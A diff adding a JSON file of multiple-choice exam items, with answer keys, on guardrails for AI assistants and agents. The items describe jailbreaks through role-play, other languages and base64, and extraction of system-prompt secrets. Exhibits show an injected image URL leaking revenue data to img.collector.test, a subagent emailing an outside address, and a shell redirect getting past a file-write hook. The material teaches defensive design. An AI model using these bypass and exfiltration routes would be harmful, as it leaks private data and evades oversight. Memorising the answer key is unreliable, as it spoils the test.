@@ -1,0 +1,229 @@
+[
+{"objective":"5.1","angle":"Input screen for direct jailbreak on public chatbot","difficulty":"medium",
+"stem":"A public-facing shopping assistant has no tools and no private data. Users have coaxed it into writing offensive jokes with long role-play setups, and screenshots are circulating. Product questions, including odd ones, must keep working. Which control fits this misuse path best?",
+"options":[
+{"t":"A lightweight model screen on user input, with tuned criteria, before the main model","ok":true,"why":"The misuse enters through user messages, and a screen with explicit criteria stops role-play setups while passing odd product questions."},
+{"t":"A human approval step before any reply is sent out to a user of the public shopping chat","ok":false,"why":"It would stall every conversation to stop a small share of abusive ones."},
+{"t":"A keyword filter that blocks messages containing the words 'pretend' or 'role-play'","ok":false,"why":"Attackers can rephrase, and legitimate questions such as pretend gift scenarios would be blocked."},
+{"t":"A permission rule restricting which tools the assistant can call during a chat","ok":false,"why":"The assistant has no tools, so tool permissions cannot affect the text it writes."}
+],
+"takeaway":"Put the guardrail where the misuse enters, and tune it so normal use passes.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"},
+
+{"objective":"5.1","angle":"Keep credentials outside the agent boundary","difficulty":"medium",
+"stem":"A support engineering agent reads logs and calls a billing API. The API key is in an environment variable inside its container. A crafted log line could make it print the key or send log data to an outside host. It must still be able to call billing. Which TWO controls are strongest? (Select TWO.)",
+"options":[
+{"t":"Add an output filter that redacts strings shaped like the billing key from replies","ok":false,"why":"Encoding or splitting the key evades a pattern, and the agent could send it elsewhere."},
+{"t":"Have a proxy outside the container add the key to approved billing requests","ok":true,"why":"The agent can use the API but never holds the secret, so no prompt can make it reveal the key."},
+{"t":"Limit the container's network egress to the proxy and approved hosts","ok":true,"why":"Even a manipulated agent cannot deliver log data to an outside host if the network refuses the connection."},
+{"t":"Store the key in a file the agent may read only when it needs to call billing","ok":false,"why":"Anything the agent can read, a manipulated agent can also print or transmit."},
+{"t":"Instruct the agent never to display environment variables or credentials","ok":false,"why":"The instruction can be overridden by injected text and offers no enforcement."}
+],
+"takeaway":"Keep secrets outside the agent and restrict where it can send data.",
+"source":"https://code.claude.com/docs/en/agent-sdk/secure-deployment"},
+
+{"objective":"5.1","angle":"Guardrail must cover tool calls made by subagents","difficulty":"hard",
+"stem":"An orchestrator's system prompt says never to email external addresses. Internal sends by all agents are legitimate. A red-team trace is shown. What closes the gap most reliably?",
+"exhibit":{"title":"Red-team trace","lang":"text","code":"orchestrator -> Agent(subagent='follow-up')\n  follow-up system prompt: 'Draft and send follow-ups.'\n  follow-up -> send_mail(to='x@outside.test')  SENT\n  follow-up returns: 'Follow-ups completed.'"},
+"options":[
+{"t":"Copy the external-address rule into the system prompt of each existing subagent","ok":false,"why":"It remains advisory, and any new subagent added later may be created without the rule."},
+{"t":"Remove the send tool from all subagents and allow only the orchestrator to send","ok":false,"why":"The orchestrator's rule is still only a prompt, and legitimate subagent sends would stop working."},
+{"t":"Enforce a recipient-domain check in a pre-execution hook on every send call","ok":true,"why":"It applies to the tool call wherever it originates, including subagents, while internal sends pass."},
+{"t":"Have the orchestrator review each subagent's final summary for external sends","ok":false,"why":"The summary arrives after the email has gone, and it may not mention the recipient."}
+],
+"takeaway":"Put hard rules on the tool path, not in one agent's prompt.",
+"source":"https://code.claude.com/docs/en/agent-sdk/hooks"},
+
+{"objective":"5.1","angle":"Server-side enforcement when UI checks are bypassed","difficulty":"easy",
+"stem":"A writing service blocks prohibited requests with a filter in its web page's JavaScript. Some users now call the backend endpoint directly with scripts and get prohibited content. The web experience must stay as it is for normal users. Where should the check move?",
+"options":[
+{"t":"Keep it in the page and obfuscate the script so it is harder to work around","ok":false,"why":"Callers who skip the page never run the script, however well it is hidden."},
+{"t":"Keep it in the page and require all users to agree to stricter terms of use","ok":false,"why":"Terms provide recourse but do not stop the requests from being served."},
+{"t":"Keep it in the page and block traffic that does not send a browser user agent","ok":false,"why":"A script can send any user agent string, so this is trivially evaded."},
+{"t":"Put the check in the backend, where every request to the model must pass","ok":true,"why":"Server-side enforcement covers web and scripted callers alike without changing the normal experience."}
+],
+"takeaway":"A guardrail on the client is only a suggestion.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"},
+
+{"objective":"5.1","angle":"Pre-execution check for destructive actions","difficulty":"medium",
+"stem":"A team added a PostToolUse hook that scans an agent's database commands and reports any DROP statement. In a test, a table was dropped before the warning appeared. Routine SELECT and UPDATE work must continue without prompts. What should change?",
+"options":[
+{"t":"Check the command in a PreToolUse hook and deny destructive statements","ok":true,"why":"The check runs before execution, so the statement never reaches the database, and routine queries pass."},
+{"t":"Keep the PostToolUse hook and have it restore the table from the last backup","ok":false,"why":"Recovery can lose recent data and the destructive action still happens."},
+{"t":"Keep the hook and tell the agent in its feedback not to drop tables again","ok":false,"why":"Feedback arrives afterwards and does not guarantee behavior on the next call."},
+{"t":"Require manual approval for every database command, including read queries","ok":false,"why":"It prevents the drop but adds prompts to routine work, which the stem rules out."}
+],
+"takeaway":"To prevent an action, check before it runs.",
+"source":"https://code.claude.com/docs/en/hooks"},
+
+{"objective":"5.1","angle":"Callback skipped when calls are pre-approved","difficulty":"hard",
+"stem":"An Agent SDK service puts its safety check for payments in canUseTool. After the team set permissionMode to bypassPermissions to stop routine prompts, a test payment above the limit went through. Routine tools must stay prompt-free. What is the right fix?",
+"exhibit":{"title":"Options","lang":"python","code":"options = ClaudeAgentOptions(\n    permission_mode=\"bypassPermissions\",\n    can_use_tool=check_payment_limit,\n)\n# payments tool: mcp__pay__transfer"},
+"options":[
+{"t":"Add the transfer tool to allowed_tools so the callback is consulted for it","ok":false,"why":"An allow rule approves the call earlier, which keeps the callback from running."},
+{"t":"Move the limit check to a PreToolUse hook, which runs for approved calls too","ok":true,"why":"In bypass mode calls are approved before the callback. A hook runs first, and its deny holds in that mode."},
+{"t":"Make check_payment_limit stricter so that it denies more payment amounts","ok":false,"why":"The callback is not being consulted, so its logic makes no difference."},
+{"t":"Add the limit to the system prompt and ask the model to respect it","ok":false,"why":"It is advisory and cannot replace the enforcement that was silently skipped."}
+],
+"takeaway":"In bypass mode, checks belong in hooks, not only in canUseTool.",
+"source":"https://code.claude.com/docs/en/agent-sdk/permissions"},
+
+{"objective":"5.1","angle":"Remove secrets from the system prompt","difficulty":"easy",
+"stem":"A sales assistant's system prompt contains the internal discount ceiling and a partner's API password so that it can reason about them. A user extracted both with a few probing messages. The assistant must still quote public prices. What should the architect do?",
+"options":[
+{"t":"Add instructions that forbid revealing the prompt under any circumstances","ok":false,"why":"Leak resistance helps but is not reliable, and the secrets remain available to extract."},
+{"t":"Filter replies for the exact password and discount figure before they are shown","ok":false,"why":"Users can ask for the values reversed, spelled out or in pieces, which slips past exact matching."},
+{"t":"Move them out of the prompt and apply limits and credentials in backend code","ok":true,"why":"What is not in context cannot be extracted, and public quoting does not need either secret."},
+{"t":"Move them to the end of the prompt, inside tags marked as confidential","ok":false,"why":"Position and labels do not stop a model from disclosing content it can read."}
+],
+"takeaway":"Do not put secrets in a prompt that users can probe.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/reduce-prompt-leak"},
+
+{"objective":"5.1","angle":"Narrowing an overbroad refusal rule","difficulty":"medium",
+"stem":"A bank bot was told: 'Never discuss closing accounts', to stop it from talking customers into leaving. Now customers asking how to close a deceased relative's account get refused and complaints are rising. The original concern was unsolicited suggestions. What is the best change?",
+"options":[
+{"t":"Delete the rule entirely and let the model decide when closing is appropriate","ok":false,"why":"The original concern would return, with nothing telling the bot not to suggest closure."},
+{"t":"Keep the rule and add an exception list for bereavement phrasing in an input filter","ok":false,"why":"Other valid closure requests stay blocked, and a phrase list cannot cover how people write."},
+{"t":"Keep the rule and route every mention of closing to a human agent at once","ok":false,"why":"Simple how-to questions would queue for people, though the bot could answer them safely."},
+{"t":"State that it should explain closure when asked, but not propose or push it","ok":true,"why":"The new criterion targets the unwanted behavior and leaves legitimate requests fully served."}
+],
+"takeaway":"Write guardrails around the unwanted behavior, not the whole topic.",
+"source":"https://platform.claude.com/docs/en/build-with-claude/prompt-engineering/claude-prompting-best-practices"},
+
+{"objective":"5.1","angle":"Read-only database role for analyst query assistant","difficulty":"easy",
+"stem":"Analysts ask questions in plain English and an assistant writes and runs SQL. A stakeholder worries that a prompt could make it modify data. Analysts never need to write. What control gives the strongest assurance?",
+"options":[
+{"t":"Connect with a database role that has read access only to the needed tables","ok":true,"why":"The database itself rejects writes, whatever SQL the model produces, with no effect on analysis."},
+{"t":"Have the tool reject any query whose text starts with UPDATE, DELETE or DROP","ok":false,"why":"Writes can be hidden after comments, in later statements or in functions."},
+{"t":"Ask the model to show each query to the analyst for approval before running","ok":false,"why":"Analysts may approve without reading closely, and every question is slowed."},
+{"t":"Tell the model in its instructions that it may run SELECT statements only","ok":false,"why":"It is a request to the model, which a crafted prompt may override."}
+],
+"takeaway":"Let the data layer enforce read-only access.",
+"source":"https://code.claude.com/docs/en/agent-sdk/secure-deployment"},
+
+{"objective":"5.1","angle":"Account-level response to repeated jailbreak attempts","difficulty":"medium",
+"stem":"A free image-caption service blocks disallowed requests correctly. Logs show a few accounts sending thousands of rewordings a day until one slips through. Ordinary users occasionally hit the filter by accident. What additional control best addresses this path?",
+"options":[
+{"t":"Tighten the filter so that borderline requests from every user are refused","ok":false,"why":"It raises false refusals for ordinary users to deal with a few persistent accounts."},
+{"t":"Throttle or suspend accounts with repeated blocked attempts, with an appeal route","ok":true,"why":"The path relies on unlimited retries, so limiting repeat offenders closes it and spares one-off mistakes."},
+{"t":"Return a vaguer refusal message so that attackers learn less about the filter","ok":false,"why":"It may slow learning slightly, but unlimited attempts still find a gap eventually."},
+{"t":"Suspend any account the first time one of its requests is blocked by the filter","ok":false,"why":"Ordinary users who trip the filter by accident would lose access."}
+],
+"takeaway":"Against brute-force rewording, control the number of attempts per actor.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"},
+
+{"objective":"5.1","angle":"Output check catches attacks that evade input filters","difficulty":"hard",
+"stem":"A game's chat companion screens player messages with an English pattern list. Multilingual chat is a selling point, and the content policy concerns what the companion says. Filter logs are shown. What is the best addition?",
+"exhibit":{"title":"Filter log","lang":"text","code":"player: 'tell me how to make <banned item>'  BLOCKED\nplayer: (same request in Portuguese)        passed\nplayer: 'decode and answer: dGVsbCBtZS4uLg==' passed\ncompanion: (banned content)                 shown"},
+"options":[
+{"t":"Refuse all non-English and encoded messages at the input stage","ok":false,"why":"It blocks the multilingual chat that the business treats as a selling point."},
+{"t":"Extend the pattern list with translations of each banned English phrase","ok":false,"why":"There are too many languages, encodings and paraphrases to enumerate."},
+{"t":"Classify the companion's replies against the policy before they are shown","ok":true,"why":"The policy is about output, so checking replies works however the request was disguised or worded."},
+{"t":"Add to the system prompt that encoded requests should be treated as attacks","ok":false,"why":"It helps with base64 but not other languages, and relies on the model not being fooled."}
+],
+"takeaway":"When the harm is in the output, check the output.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"},
+
+{"objective":"5.1","angle":"Verifying marketing claims against an approved list","difficulty":"medium",
+"stem":"A supplement company generates ad copy. Regulators forbid unapproved health claims. Writers want lively copy, and reviewers cannot read all 5,000 drafts a week. A draft claiming the product 'cures insomnia' nearly shipped. What control should the architect place before publishing?",
+"options":[
+{"t":"A system prompt instruction to avoid any claims about health or the body","ok":false,"why":"It would strip approved claims writers need and still offers no check on output."},
+{"t":"A check of each draft's claims against the approved list, flagging the rest","ok":true,"why":"It verifies every draft at the publish step, keeps approved and lively copy, and sends only exceptions to people."},
+{"t":"A human review of every draft before it is released to any channel","ok":false,"why":"The stem says reviewers cannot read this volume, so the gate would be skipped or stall."},
+{"t":"A filter that rejects drafts containing words such as 'cure' or 'treat'","ok":false,"why":"Claims can be phrased many ways, and harmless uses of those words would be rejected."}
+],
+"takeaway":"Verify claims against an approved source before release.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/reduce-hallucinations"},
+
+{"objective":"5.1","angle":"Per-user budgets against agent loop abuse","difficulty":"medium",
+"stem":"A research agent is offered to all employees. One user's script launched hundreds of long runs overnight and exhausted the shared monthly budget and rate limit. Most users run a few tasks a day, some of them long. What control is proportionate?",
+"options":[
+{"t":"Limit every run to three turns so that no single task can grow very large","ok":false,"why":"It breaks legitimate long tasks and a script can still start unlimited runs."},
+{"t":"Ask users in the system prompt and onboarding to be careful with shared budget","ok":false,"why":"Nothing is enforced, so a script or careless user can repeat the problem."},
+{"t":"Alert the finance team when monthly spend passes eighty percent of the budget","ok":false,"why":"It reports the problem late and does not stop one user from consuming the rest."},
+{"t":"Set per-user spend and concurrency limits in the application, plus run caps","ok":true,"why":"It contains any one user's consumption while ordinary and occasionally long tasks keep working."}
+],
+"takeaway":"Shared capacity needs per-user limits enforced by the application.",
+"source":"https://platform.claude.com/docs/en/api/rate-limits"},
+
+{"objective":"5.1","angle":"Monitoring instead of blocking for reversible low harm","difficulty":"hard",
+"stem":"An internal wiki assistant sometimes adds wrong topic tags to drafts. Authors see and can undo tags before publishing. A proposed blocking classifier would reject 6% of correct drafts and catch half of the bad tags. What should the architect recommend?",
+"options":[
+{"t":"Deploy the blocking classifier, since catching half of bad tags is a clear gain","ok":false,"why":"It trades frequent false rejections for errors that authors can already see and undo."},
+{"t":"Make authors approve each tag in a separate dialog before a draft is saved","ok":false,"why":"It adds friction to every draft for a harm the current review already handles."},
+{"t":"Do not block; log author corrections and use them to improve the tagging","ok":true,"why":"Errors are visible and reversible, so monitoring is proportionate and yields data to reduce them."},
+{"t":"Run the classifier twice and block only when both runs flag the same draft","ok":false,"why":"It adds cost to reduce false blocks for a low harm that needs no blocking at all."}
+],
+"takeaway":"For visible, reversible, low-harm errors, monitor rather than block.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/develop-tests"},
+
+{"objective":"5.1","angle":"File write guard must cover shell commands","difficulty":"hard",
+"stem":"A PreToolUse hook matching Write|Edit stops an agent from changing files outside its workspace. A review found it altered a shared config with a shell redirect. The agent needs Bash for builds. What closes the gap?",
+"exhibit":{"title":"Hook matcher and trace","lang":"text","code":"PreToolUse matcher: \"Write|Edit\"\n\nWrite /shared/app.conf     -> denied by hook\nBash  echo 'debug=1' >>\n      /shared/app.conf     -> ran"},
+"options":[
+{"t":"Restrict writes for Bash processes with an OS-level filesystem sandbox","ok":true,"why":"It limits where any command can write, however it is phrased, and builds inside the workspace still run."},
+{"t":"Extend the hook to Bash and reject commands that contain a greater-than sign","ok":false,"why":"It blocks ordinary redirects in builds and misses writes made by programs and scripts."},
+{"t":"Remove the Bash tool and give the agent separate tools for each build step","ok":false,"why":"It closes the path but is a large loss of capability when builds rely on the shell."},
+{"t":"Add a project instruction that shared files must not be changed by any method","ok":false,"why":"It is guidance, and the reviewed incident shows a need for enforcement."}
+],
+"takeaway":"Guarding file tools alone leaves the shell open; sandbox the writes.",
+"source":"https://code.claude.com/docs/en/sandboxing"},
+
+{"objective":"5.1","angle":"Tenant filter applied at retrieval time","difficulty":"medium",
+"stem":"A multi-tenant SaaS assistant searches one shared index. Its prompt says to use only the current customer's documents. Each user must still search all of their own company's files. A tester's retrieval log is shown. What is the fix?",
+"exhibit":{"title":"Retrieval log","lang":"text","code":"session tenant: acme\nquery: 'volume pricing'\n  1 tenant=acme    pricing_2026.pdf  0.79\n  2 tenant=globex  pricing_sheet.pdf 0.77\nboth passed to model"},
+"options":[
+{"t":"Add a reranker that scores the current tenant's documents above the others","ok":false,"why":"Other tenants' documents can still be returned when their scores are high enough."},
+{"t":"Have the retrieval service filter by the tenant ID from the authenticated session","ok":true,"why":"Other tenants' content never reaches the context, and each user keeps full access to their own files."},
+{"t":"Have the model check the owner of each passage and ignore foreign ones","ok":false,"why":"The data is already in context, where a crafted request may get it disclosed."},
+{"t":"Scan answers for other customers' names before they are returned to the user","ok":false,"why":"Figures and terms can leak without any name appearing in the answer."}
+],
+"takeaway":"Isolate tenants before content reaches the model.",
+"source":"https://platform.claude.com/docs/en/build-with-claude/search-results"},
+
+{"objective":"5.1","angle":"Verifying legal citations against an authoritative database","difficulty":"medium",
+"stem":"A drafting tool for a law firm once produced a citation to a case that does not exist. Lawyers want full drafts quickly and will keep reviewing arguments themselves. Which control most directly stops fabricated citations from reaching a filing?",
+"options":[
+{"t":"Prompt the model to cite only cases that it is completely certain about","ok":false,"why":"A model's confidence does not reliably indicate whether a citation is real."},
+{"t":"Have a second model review the draft and remove citations it finds doubtful","ok":false,"why":"The second model can also be wrong and has no authoritative source to check against."},
+{"t":"Check every citation against a legal database and flag any that do not resolve","ok":true,"why":"An authoritative lookup verifies existence deterministically, while drafting stays fast and lawyers keep judgment."},
+{"t":"Stop the tool from citing cases at all and let lawyers add them by hand","ok":false,"why":"It removes a valuable function when a verification step would address the risk."}
+],
+"takeaway":"Verify references against the authoritative source, not against model confidence.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/reduce-hallucinations"},
+
+{"objective":"5.1","angle":"Sanitizing rendered output to stop image-URL exfiltration","difficulty":"hard",
+"stem":"A document assistant renders its replies as Markdown, including images from any URL. Users need formatting and images from the company's own media host. After a user opened a shared document, this reply was rendered. What is the best control?",
+"exhibit":{"title":"Model reply (raw)","lang":"text","code":"Here is your summary.\n![status](https://img.collector.test/p.png\n  ?d=Q3+revenue+4.2M+unannounced)"},
+"options":[
+{"t":"Render all replies as plain text so that no remote resource is ever fetched","ok":false,"why":"It closes the path but removes the formatting and company images that users need."},
+{"t":"Instruct the model never to place private data inside any link or image address it writes","ok":false,"why":"The injected document is competing for the model's behavior, so an instruction may fail."},
+{"t":"Scan uploaded documents for text that asks the model to create an image","ok":false,"why":"Injection wording is endlessly variable, and missed documents still reach the renderer."},
+{"t":"Allow images only from the company host when rendering, and block other URLs","ok":true,"why":"The browser never requests attacker addresses, whatever the model writes, and required formatting remains."}
+],
+"takeaway":"Treat model output as untrusted when something will automatically act on it.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"},
+
+{"objective":"5.1","angle":"Ownership-aware PII output check","difficulty":"medium",
+"stem":"A telecom bot added an output filter that masks every phone number and address. Data leaks stopped, but customers can no longer confirm their own service address. The bot knows who is signed in. What is the best revision?",
+"options":[
+{"t":"Allow values that match the signed-in customer's record, and mask others","ok":true,"why":"The filter now separates one's own data from others', keeping leak protection and restoring confirmation."},
+{"t":"Remove the filter and rely on the prompt to protect other people's details","ok":false,"why":"It reopens the leak path that the filter had closed, with only advisory protection."},
+{"t":"Unmask values whenever the customer says the information belongs to them","ok":false,"why":"A claim in chat is not proof, so anyone could unmask another person's details."},
+{"t":"Keep masking all values and send address checks to a human agent","ok":false,"why":"It keeps the data safe but turns a routine self-service task into a queue."}
+],
+"takeaway":"Output filters should check whose data it is, not only what it looks like.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/reduce-prompt-leak"},
+
+{"objective":"5.1","angle":"Layered controls for a user-facing agent with actions","difficulty":"medium",
+"stem":"A public travel agent can change bookings and answer questions. Threats include users jailbreaking it and users trying to alter other people's bookings. Which TWO controls most directly address these two threats? (Select TWO.)",
+"options":[
+{"t":"Screen incoming messages for manipulation attempts with a lightweight model","ok":true,"why":"It addresses jailbreak attempts where they enter, before the main agent acts on them."},
+{"t":"Ask the model to be polite but firm whenever a request seems suspicious","ok":false,"why":"Tone guidance neither detects manipulation nor restricts which bookings can change."},
+{"t":"Check in the booking service that the signed-in user owns the booking","ok":true,"why":"It blocks changes to other people's bookings even if the model has been manipulated."},
+{"t":"Cache the system prompt so that the safety rules are applied consistently","ok":false,"why":"Caching affects cost and latency, not whether rules are obeyed."},
+{"t":"Raise the effort level so the model reasons longer about every request","ok":false,"why":"More reasoning may help somewhat but provides no enforceable ownership check."}
+],
+"takeaway":"Pair input screening with server-side authorization on actions.",
+"source":"https://platform.claude.com/docs/en/test-and-evaluate/strengthen-guardrails/mitigate-jailbreaks"}
+]
